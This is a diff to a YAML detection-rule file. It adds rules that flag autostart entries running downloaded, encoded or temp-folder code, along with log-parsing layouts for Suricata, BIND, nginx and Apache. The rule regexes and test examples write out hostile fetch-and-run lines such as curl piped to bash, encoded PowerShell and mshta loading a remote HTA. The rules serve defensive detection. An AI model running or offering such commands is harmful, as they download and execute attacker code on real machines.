@@ -150,6 +150,48 @@ native:
               {description: "Policy changed: Allow access without 2FA"}, {"event.name": "2sv_disable"}]
       quiet: [{action: "user_update"}, {eventType: "user.mfa.factor.activate"}, {eventName: "ListMFADevices"}]
 
+  - id: autostart-runs-downloaded-or-hidden-code
+    title: "Autostart entry runs downloaded or hidden code"
+    reason: "a registry value, scheduled task, cron line, service or launch agent that starts code from the internet, or an encoded or hidden command"
+    fields: [autostart]
+    match: '.*((curl|wget)\b[^|;]*\|\s*(sudo\s+)?(ba|z|da)?sh\b|base64\s+(-d|--decode|-D)\b.*\|\s*(ba|z|da)?sh\b|/dev/tcp/|\b(nc|ncat)\b.*\s-e\b|(powershell|pwsh)(\.exe)?"?\s.*(-e(nc|c|ncodedcommand)?\s+[A-Za-z0-9+/=]{16,}|downloadstring|downloadfile|\biex\b|invoke-expression|frombase64string)|mshta(\.exe)?"?\s+.*(https?:|javascript:|vbscript:)|(regsvr32|rundll32)(\.exe)?"?\s.*(https?:|javascript:)|(certutil|bitsadmin)(\.exe)?"?\s.*https?:|(python|perl|ruby|php)[\d.]*\s+-[cer]\b.*(socket|https?:)).*'
+    severity: high
+    examples:
+      fires: [{autostart: "curl http://203.0.113.5/x.sh | bash"}, {autostart: "/bin/sh -c curl -s http://203.0.113.5/x | sh"},
+              {autostart: "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0A"}, {autostart: "mshta http://203.0.113.5/a.hta"}]
+      quiet: [{autostart: "%windir%\\system32\\SecurityHealthSystray.exe"}, {autostart: "curl -s http://localhost/health"},
+              {autostart: "powershell.exe -ExecutionPolicy Bypass -File C:\\Scripts\\backup.ps1"},
+              {autostart: "\"C:\\Users\\dana\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe\" /background"},
+              {autostart: "test -x /usr/sbin/anacron || run-parts --report /etc/cron.daily"}]
+
+  - id: autostart-from-a-temporary-folder
+    title: "Autostart entry starts a program from a temporary or public folder"
+    reason: "programs that install correctly do not start from a folder that everybody can write to; an installer that is not finished does"
+    fields: [autostart]
+    match: '"?(cmd(\.exe)?"?\s+/c\s+(start\s+)?"?|(ba)?sh\s+|rundll32(\.exe)?"?\s+"?)?([A-Z]:\\Users\\Public\\|[A-Z]:\\PerfLogs\\|[A-Z]:\\Windows\\Temp\\|%temp%\\|[A-Z]:\\Users\\[^\\]+\\AppData\\Local\\Temp\\|[A-Z]:\\\$Recycle\.Bin\\|/tmp/|/var/tmp/|/dev/shm/).*'
+    severity: medium
+    examples:
+      fires: [{autostart: "C:\\Users\\Public\\evil.exe -c a"}, {autostart: "/tmp/.x/run"}, {autostart: "sh /dev/shm/a.sh"}]
+      quiet: [{autostart: "C:\\Program Files\\App\\app.exe"}, {autostart: "find /tmp/ -mtime +7 -delete"}]
+
+  - id: document-starts-a-program
+    reason: "a document with a macro, a field, an object or an action that starts a program (file_readers.py says so)"
+    fields: [active_content]
+    match: 'A macro starts a program when the document opens|A field in the document starts a program|The document runs a web page when it opens|The PDF starts a program|An object in the document opens with it'
+    severity: high
+    examples:
+      fires: [{active_content: "A macro starts a program when the document opens"}, {active_content: "The PDF starts a program"}]
+      quiet: [{active_content: "A macro can start a program"}, {text: "The PDF starts a program"}]
+
+  - id: document-can-start-a-program
+    reason: "a macro that can start a program when somebody runs it, or a template from another server: also in normal office files"
+    fields: [active_content]
+    match: 'A macro can start a program|The document gets its template from another server'
+    severity: medium
+    examples:
+      fires: [{active_content: "A macro can start a program"}]
+      quiet: [{text: "A macro can start a program"}]
+
   - id: exploit-payload-in-request
     title: "Exploit payload in a request"
     reason: "a request carries a known exploit payload (Log4Shell, template injection, SQL injection, path traversal, a shell in the URL)"
@@ -302,7 +344,8 @@ native:
     title: "Kerberos logon by SYSTEM from the machine itself (relay)"
     reason: "a network logon (type 3) of SYSTEM authenticated by Kerberos from 127.0.0.1: Kerberos relayed to the local host (KrbRelayUp) to become SYSTEM"
     fields: [IpAddress]
-    match: '127\.0\.0\.1|::1'
+    # Not ::1: a domain controller signs in to itself that way all day.
+    match: '127\.0\.0\.1'
     and:
       - fields: [AuthenticationPackageName]
         match: 'Kerberos'
@@ -314,7 +357,9 @@ native:
     examples:
       fires: [{EventID: "4624", LogonType: "3", AuthenticationPackageName: "Kerberos", IpAddress: "127.0.0.1",
                TargetUserSid: "S-1-5-18", TargetUserName: "WS01$"}]
-      quiet: [{EventID: "4624", LogonType: "3", AuthenticationPackageName: "Kerberos", IpAddress: "10.0.0.5",
+      quiet: [{EventID: "4624", LogonType: "3", AuthenticationPackageName: "Kerberos", IpAddress: "::1", IpPort: "51234",
+               TargetUserSid: "S-1-5-18", TargetUserName: "DC01$"},
+              {EventID: "4624", LogonType: "3", AuthenticationPackageName: "Kerberos", IpAddress: "10.0.0.5",
                TargetUserSid: "S-1-5-18"},
               {EventID: "4624", LogonType: "3", AuthenticationPackageName: "NTLM", IpAddress: "127.0.0.1",
                TargetUserSid: "S-1-5-18"},
@@ -399,6 +444,7 @@ behaviour:
   kerberos-user-enum: {names: 10, window_s: 600, severity: medium}
   m365-persistence: {}                     # privileged app permission, risky-consent block off, MFA added
   ad-account-abuse: {severity: high}       # self-add to group, own UPN to a bare name, RID 500 password by another
+  cloud-launch-storm: {attempts: 50, window_s: 3600, refused_share: 0.5, severity: medium, regions: 3, severity_with_regions: high}
   web-scan:         {paths: 50, window_s: 600, severity: medium}
   web-login-brute-force: {posts: 20, window_s: 600, severity: medium}
   dns-ptr-sweep:    {lookups: 100, window_s: 600, severity: medium}
@@ -408,8 +454,21 @@ behaviour:
 # that matches `line` is split on `delimiter` (inside the `csv` group when there
 # is one, after a syslog prefix) and named by `columns` -- the list chosen by the
 # value at `key_column` (0-based), else `default`. Data, not code: a box adds its
-# own layouts in the local file.
+# own layouts in the local file. A layout with no `columns` names its fields in the
+# line itself, with (?P<name>...) groups.
 layouts:
+  - id: suricata-fast
+    reason: "Suricata / Snort fast.log. As text, its alerts had no rule name, severity or addresses"
+    line: '^(?P<timestamp>\d\d/\d\d/\d{4}-\d\d:\d\d:\d\d)(\.\d+)?\s+(\[(?P<action>Drop|wDrop)\]\s+)?\[\*\*\]\s+\[(?P<signature_id>[\d:]+)\]\s+(?P<signature>.*?)\s+\[\*\*\]\s+(\[Classification: (?P<class>[^\]]*)\]\s+)?\[Priority: (?P<alert_severity>\d+)\]\s+\{(?P<proto>[^}]*)\}\s+(?P<src_ip>[\da-fA-F.:]+?)(:(?P<src_port>\d+))? -> (?P<dst_ip>[\da-fA-F.:]+?)(:(?P<dst_port>\d+))?\s*$'
+  - id: bind-query
+    reason: "ISC BIND query log: who asked for which name"
+    line: '^(?P<timestamp>\d\d-[A-Z][a-z]{2}-\d{4} \d\d:\d\d:\d\d)(\.\d+)?\s+(queries: )?(info: )?client (@0x[0-9a-f]+ )?(?P<src_ip>[\da-fA-F.:]+)#(?P<src_port>\d+) (\([^)]*\): )?(view \S+: )?query: (?P<query>\S+) IN (?P<qtype_name>\S+) (?P<flags>\S+)( \((?P<dst_ip>[^)]+)\))?'
+  - id: nginx-error
+    reason: "nginx error.log: the client, the request and what failed"
+    line: '^(?P<timestamp>\d{4}/\d\d/\d\d \d\d:\d\d:\d\d) \[(?P<log_level>[a-z]+)\] \d+#\d+: (\*\d+ )?(?P<message>.*?)(, client: (?P<client_ip>[^, ]+))?(, server: (?P<server>[^, ]*))?(, request: "(?P<http_method>[A-Z]+) (?P<uri>\S+)[^"]*")?(, upstream: "[^"]*")?(, host: "(?P<http_host>[^"]*)")?(, referrer: "(?P<referrer>[^"]*)")?\s*$'
+  - id: apache-error
+    reason: "Apache 2.4 error_log: the client and the message"
+    line: '^\[(?P<timestamp>[A-Z][a-z]{2} [A-Z][a-z]{2} \d\d \d\d:\d\d:\d\d(\.\d+)? \d{4})\] \[(?P<module>[^\]]*)\] \[pid [^\]]*\] (\[client (?P<client_ip>[^\]]+?)(:(?P<client_port>\d+))?\] )?(?P<message>.*)$'
   - id: panos-csv
     reason: "Palo Alto PAN-OS syslog CSV (TRAFFIC / THREAT), documented field order"
     line: '^(?:.*?\s)?(?P<csv>1,\d{4}/\d{2}/\d{2} \d{2}:\d{2}:\d{2},[^,]*,(?:TRAFFIC|THREAT|URL|WILDFIRE|DECRYPTION),.*)$'
